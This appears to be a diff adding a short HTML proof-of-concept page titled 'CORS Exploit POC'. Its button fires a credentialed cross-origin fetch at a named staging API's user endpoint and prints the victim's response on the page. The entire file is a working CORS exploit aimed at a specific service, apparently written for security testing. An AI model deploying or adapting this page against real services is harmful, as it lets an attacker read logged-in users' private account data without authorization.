@@ -1,0 +1,21 @@
+<!DOCTYPE html>
+<html>
+<head><title>CORS POC</title></head>
+<body>
+<h2>🚨 CORS Exploit POC</h2>
+<button onclick="cors()">💥 Test Response</button>
+<pre id="out"></pre>
+
+<script>
+function cors(){
+fetch("https://api-staging.mokapos.com/api/v1/user", {
+    method: "GET",
+    credentials: "include"
+})
+.then(r => r.text())
+.then(t => document.getElementById("out").innerText = t)
+.catch(e => document.getElementById("out").innerText = "ERROR: " + e);
+}
+</script>
+</body>
+</html>
